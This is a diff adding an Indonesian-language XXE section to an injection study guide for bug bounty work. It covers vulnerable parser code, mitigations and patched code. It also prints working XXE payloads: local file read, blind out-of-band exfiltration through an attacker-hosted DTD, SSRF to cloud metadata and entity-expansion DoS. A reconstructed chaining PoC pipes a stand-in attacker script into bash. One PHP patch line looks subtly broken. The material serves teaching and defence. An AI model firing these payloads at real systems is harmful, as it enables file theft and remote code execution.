@@ -10,9 +10,13 @@
 > **Catatan kejujuran**: PoC di §4 setiap sub-bagian adalah **skenario
 > ilustratif yang dikonstruksi untuk pembelajaran** (domain `target.tld`
 > fiktif), bukan klaim eksploitasi nyata terhadap target program bug
-> bounty kita — kita belum punya temuan SQLi/command-injection/SSTI
-> confirmed di target internal per hari ini. Begitu ada temuan nyata,
-> bagian ini akan diupdate dengan bukti request/response asli.
+> bounty kita — kita belum punya temuan SQLi/command-injection/SSTI/XXE
+> confirmed di target internal per hari ini. Studi kasus XXE di
+> Bagian IV §4 adalah **rekonstruksi teknis** dari deskripsi publik
+> singkat sebuah temuan pihak lain (YesWeHack), bukan payload asli
+> peneliti itu — ditandai jelas sebagai rekonstruksi, bukan reproduksi.
+> Begitu ada temuan nyata dari target internal, bagian ini akan
+> diupdate dengan bukti request/response asli.
 
 ---
 
@@ -34,10 +38,10 @@ parser, dst) tanpa pemisahan yang benar antara **data** dan
 | **XXE (XML External Entity)** | XML parser | Baca file lokal, SSRF, kadang RCE |
 
 Dokumen ini membahas **SQL Injection secara penuh** (template 5-bagian
-lengkap) sebagai flagship, lalu **Command Injection** dan **SSTI**
-dengan kedalaman sama karena keduanya langsung RCE dan sangat relevan
-untuk red team. NoSQL & LDAP dibahas lebih ringkas di akhir sebagai
-pelengkap.
+lengkap) sebagai flagship, lalu **Command Injection**, **SSTI**, dan
+**XXE** dengan kedalaman sama karena keempatnya langsung RCE/high-impact
+dan sangat relevan untuk red team. NoSQL & LDAP dibahas lebih ringkas
+di akhir sebagai pelengkap.
 
 ---
 
@@ -669,7 +673,276 @@ def greet():
 
 ---
 
-# BAGIAN IV — NoSQL Injection & LDAP Injection (Ringkas)
+# BAGIAN IV — XXE (XML External Entity)
+
+## 1. Mekanisme & Akar Masalah (Root Cause)
+
+XXE terjadi ketika aplikasi memparsing XML dari input tidak tepercaya
+dengan parser yang **tidak menonaktifkan DTD (Document Type
+Definition) eksternal dan resolusi external entity**. Standar XML
+sendiri mengizinkan sebuah dokumen mendefinisikan "entity" custom yang
+isinya diambil dari sumber eksternal (file lokal, URL) — fitur ini
+jarang dibutuhkan aplikasi web, tapi parser XML dari banyak bahasa
+**mengaktifkannya secara default**, terutama di versi library yang
+sudah lama tidak diupdate (lihat `A06-vulnerable-components.md`).
+
+**Kode rentan (Java — `DocumentBuilderFactory` default):**
+
+```java
+// VULNERABLE — konfigurasi default, DTD eksternal & external entity AKTIF
+DocumentBuilderFactory factory = DocumentBuilderFactory.newInstance();
+DocumentBuilder builder = factory.newDocumentBuilder();
+Document doc = builder.parse(userSuppliedXmlInputStream); // parsing XML dari request user
+```
+
+**Kode rentan (PHP — `libxml` tanpa disable entity loader, versi lama):**
+
+```php
+<?php
+// VULNERABLE di PHP < 8.0 — libxml_disable_entity_loader() default FALSE
+$xml = simplexml_load_string($userInput); // parsing langsung, DTD eksternal diproses
+```
+
+**Kode rentan (Python — `lxml`/`xml.etree` tanpa resolver aman):**
+
+```python
+from lxml import etree
+# VULNERABLE — resolve_entities default True di versi lama
+parser = etree.XMLParser()
+tree = etree.parse(user_xml_file, parser)
+```
+
+**Kode rentan (.NET — `XmlDocument` versi lama):**
+
+```csharp
+// VULNERABLE di .NET Framework versi lama — DTD processing enabled by default
+XmlDocument doc = new XmlDocument();
+doc.LoadXml(userSuppliedXml);
+```
+
+### Kenapa XXE sering jadi titik awal rantai serangan, bukan tujuan akhir
+
+XXE sendiri "cuma" baca file/buat request keluar — dampaknya baru jadi
+**critical** kalau hasil baca file itu **dirantai** ke langkah
+berikutnya: credential/config yang terbaca dipakai untuk akses sistem
+lain, atau (seperti kasus command injection di dokumen ini) data yang
+dibocorkan XXE ternyata dipakai sebagai parameter di operasi shell
+yang tidak di-escape di bagian aplikasi lain.
+
+## 2. Pemetaan Target: Fitur & Endpoint yang Wajib Diincar
+
+| Fitur/Endpoint | Kenapa Rawan | Indikator Recon |
+|---|---|---|
+| **SAML SSO (Single Sign-On)** | SAML assertion adalah XML, dan **harus** diparsing SEBELUM user terautentikasi — endpoint ini secara desain unauthenticated, jadi XXE di sini langsung exploitable tanpa kredensial apa pun | Endpoint `/saml/acs`, `/sso/callback`, parameter `SAMLResponse` (base64-encoded XML) |
+| **SOAP API / Web Service (`.asmx`, `.svc`)** | Seluruh body request SOAP adalah XML — endpoint legacy enterprise historically penuh XXE | `Content-Type: text/xml`, `application/soap+xml`; WSDL yang accessible publik |
+| **Upload dokumen Office (DOCX, XLSX, PPTX) atau SVG** | Format-format ini **adalah** ZIP berisi file XML internal (DOCX = ZIP + `document.xml`, dst) — kalau server memparsing isi file itu untuk preview/konversi/ekstraksi teks, XXE bisa dipicu dari dalam file yang terlihat seperti dokumen biasa | Fitur upload dokumen dengan preview/ekstraksi konten otomatis |
+| **RSS/Atom feed parser** (fitur import feed eksternal) | Format feed adalah XML, konten feed itu sendiri sepenuhnya dikontrol pemilik URL feed (bisa attacker) | Fitur "Add RSS feed"/"Import from URL" |
+| **Konfigurasi/import data berbasis XML** (import settings, bulk import produk via XML) | Sama seperti SOAP — seluruh payload adalah XML yang diparsing langsung | Endpoint import yang menerima `Content-Type: application/xml` atau ekstensi `.xml` |
+| **API yang mendukung multi-format (JSON **dan** XML) untuk endpoint yang sama** | Tim dev kadang hardening jalur JSON dengan baik tapi lupa jalur XML-nya sama sekali, karena asumsi "semua klien pakai JSON" | Coba ubah `Content-Type` ke `application/xml` di endpoint yang biasanya terima JSON, lihat apakah tetap diproses |
+
+## 3. Metodologi & Teknik Eksploitasi
+
+### 3.1 Deteksi dasar — baca file lokal (in-band)
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<data>&xxe;</data>
+```
+
+Kirim sebagai body request ke endpoint yang terima XML. Kalau isi
+`/etc/passwd` muncul di response (langsung ditampilkan, atau lewat
+error message) — confirmed **in-band XXE**.
+
+### 3.2 Error-based XXE (kalau konten tidak langsung di-echo)
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ENTITY % file SYSTEM "file:///etc/passwd">
+  <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">
+  %eval;
+  %error;
+]>
+<data>test</data>
+```
+
+Teknik ini sengaja memicu error yang **memuat isi file** di dalam
+pesan error (karena mencoba membuka path yang tidak ada, dengan isi
+file di-inject ke dalam path itu) — berguna kalau aplikasi tidak
+me-render entity langsung ke response tapi menampilkan error parsing.
+
+### 3.3 Blind XXE — Out-of-Band (OOB) via DTD eksternal
+
+Kalau tidak ada output yang terlihat sama sekali:
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ENTITY % xxe SYSTEM "http://attacker-oob-server.com/evil.dtd">
+  %xxe;
+]>
+<data>test</data>
+```
+
+Isi `evil.dtd` di server attacker:
+```xml
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker-oob-server.com/?data=%file;'>">
+%eval;
+%exfil;
+```
+
+Server target akan fetch `evil.dtd` dari server attacker, lalu
+mengeksekusi instruksi di dalamnya yang mengirim **isi file** sebagai
+parameter URL balik ke server attacker — exfiltrasi data lewat DNS/HTTP
+callback, terdeteksi di listener OOB (`interactsh-client`, tool lokal
+kita).
+
+### 3.4 XXE → SSRF (tanpa perlu baca file)
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/">
+]>
+<data>&xxe;</data>
+```
+
+XXE bisa dipakai murni sebagai **SSRF primitive** — `SYSTEM` identifier
+tidak harus `file://`, bisa `http://` ke internal network atau cloud
+metadata (lihat `A10-ssrf.md` §5 untuk detail eksploitasi metadata
+per-provider).
+
+### 3.5 Billion Laughs / XML Entity Expansion (Denial of Service)
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE lolz [
+  <!ENTITY lol "lol">
+  <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+  <!-- ... berlanjut sampai lol9, tiap level melipatgandakan 10x -->
+]>
+<lolz>&lol9;</lolz>
+```
+
+Entity yang saling mereferensikan membuat parser mencoba expand jadi
+**miliaran karakter** dari payload yang cuma beberapa KB — memory
+exhaustion, DoS murni tanpa perlu baca file apa pun.
+
+## 4. Studi Kasus & PoC — Rekonstruksi Chaining XXE → Command Injection (Ilustratif)
+
+> Skenario ini direkonstruksi dari deskripsi publik singkat sebuah
+> temuan YesWeHack (CVSS 10.0, unauthenticated RCE) — detail payload
+> exact tidak dipublikasikan peneliti aslinya, jadi PoC di bawah adalah
+> **rekonstruksi teknis yang masuk akal** berdasarkan pola yang
+> dijelaskan ("parser XML salah konfigurasi" → "baca config internal"
+> → "shell command tidak di-escape"), bukan reproduksi payload asli.
+
+**Tahap 1 — XXE di endpoint SSO unauthenticated:**
+
+```http
+POST /sso/saml/acs HTTP/1.1
+Host: target.tld
+Content-Type: application/xml
+
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///opt/app/config/internal-services.xml">
+]>
+<samlp:Response>&xxe;</samlp:Response>
+
+HTTP/1.1 400 Bad Request
+{"error": "SAML parsing failed: <internal-services><service name=\"report-generator\" host=\"10.0.5.12\" binary=\"/opt/tools/convert\"/></internal-services>"}
+```
+
+Isi file config (path binary internal, hostname service lain) bocor
+lewat error message parsing yang tidak disaring.
+
+**Tahap 2 — Command injection di fitur yang memakai parameter dari config ini:**
+
+Fitur lain (misal "regenerate report"/"sync service") yang membangun
+command shell memakai `host`/`binary` dari config yang sama:
+
+```javascript
+// Pola root cause (lihat A03 §Bagian II)
+exec(`${binaryPath} --target ${serviceHost} --mode sync`);
+```
+
+Kalau `serviceHost` ternyata bisa dipengaruhi (lewat endpoint config
+lain yang juga tidak divalidasi, atau karena value yang sama dipakai
+di query parameter publik), attacker menyisipkan payload command
+injection ke dalamnya:
+
+```http
+POST /sync-service HTTP/1.1
+Host: target.tld
+Content-Type: application/json
+
+{"host": "10.0.5.12; curl http://attacker.com/shell.sh | bash;"}
+
+HTTP/1.1 200 OK
+```
+
+**Hasil akhir**: RCE penuh, **tanpa autentikasi** — attacker tidak
+pernah perlu login, karena titik masuk pertama (XXE) ada di endpoint
+SSO yang secara desain harus unauthenticated.
+
+**Chaining lesson (kenapa CVSS 10.0 masuk akal)**: unauthenticated +
+network-exploitable + impact RCE penuh = skor tertinggi di CVSS. Dua
+bug "sedang" (XXE info-disclosure + command injection yang butuh
+parameter spesifik) saling melengkapi jadi critical murni lewat
+chaining, bukan karena salah satu bug itu sendiri sudah critical.
+
+## 5. Remediasi & Mitigasi Teknis
+
+**Patched (Java):**
+
+```java
+DocumentBuilderFactory factory = DocumentBuilderFactory.newInstance();
+factory.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true); // blok DTD total
+factory.setXIncludeAware(false);
+factory.setExpandEntityReferences(false);
+DocumentBuilder builder = factory.newDocumentBuilder();
+```
+
+**Patched (PHP ≥ 8.0, entity loader sudah disabled by default; untuk versi lama):**
+
+```php
+<?php
+libxml_set_external_entity_loader(null); // blok entity loader eksternal
+$xml = simplexml_load_string($userInput, 'SimpleXMLElement', LIBXML_NOENT | LIBXML_DTDLOAD ? 0 : 0);
+```
+
+**Patched (Python — `lxml`):**
+
+```python
+from lxml import etree
+parser = etree.XMLParser(resolve_entities=False, no_network=True, dtd_validation=False)
+tree = etree.parse(user_xml_file, parser)
+```
+
+**Patched (.NET):**
+
+```csharp
+XmlReaderSettings settings = new XmlReaderSettings();
+settings.DtdProcessing = DtdProcessing.Prohibit; // blok DTD total
+XmlReader reader = XmlReader.Create(userSuppliedXmlStream, settings);
+```
+
+| Lapisan | Mitigasi |
+|---|---|
+| Aplikasi | **Nonaktifkan DTD eksternal & external entity resolution** di level konfigurasi parser — ini satu-satunya mitigasi yang benar-benar menutup XXE, bukan sanitasi input (sintaks DTD terlalu fleksibel untuk di-blocklist string) |
+| Dependency | Update library parser XML ke versi yang sudah secure-by-default (banyak bahasa modern sudah menonaktifkan DTD eksternal di versi terbaru) — lihat `A06-vulnerable-components.md` |
+| Desain | Kalau memungkinkan, ganti format input dari XML ke JSON untuk endpoint baru (JSON secara desain tidak punya konsep DTD/external entity) |
+| Defense-in-depth | Jalankan proses parsing XML di sandbox/container terisolasi dengan akses filesystem & network minimal — kalau XXE tetap lolos karena kelalaian konfigurasi, dampaknya dibatasi |
+
+---
+
+# BAGIAN V — NoSQL Injection & LDAP Injection (Ringkas)
 
 ## NoSQL Injection (MongoDB)
 
@@ -726,4 +999,7 @@ library mendukung.
 | `AGENTS.md` §9 | Trigger playbook RCE (`_playbooks/rce.md`) — mencakup SQLi/command-injection/SSTI/deserialization |
 | `_catatan-belajar/celah-kritis-dan-sinyal-arsitektur.md` §1, §5 | Ranking bahaya RCE-class + sinyal arsitektur (file processing, legacy app) |
 | memory `recon-flag-rce-feature-signals` | Daftar fitur yang wajib diflag proaktif saat recon (ping/convert/backup/webhook) |
+| `_catatan-belajar/owasp-top10/A10-ssrf.md` §5 | XXE → SSRF (Bagian IV §3.4) — eksploitasi cloud metadata lanjutan |
+| `_catatan-belajar/owasp-top10/A06-vulnerable-components.md` | Root cause XXE sering berasal dari library parser XML versi lama |
+| `~/go/bin/interactsh-client` | OOB listener untuk blind XXE (Bagian IV §3.3) |
 | `~/tools/SSTImap/`, `commix`, `sqlmap` | Tool lokal untuk screening (lihat AGENTS.md §8) |
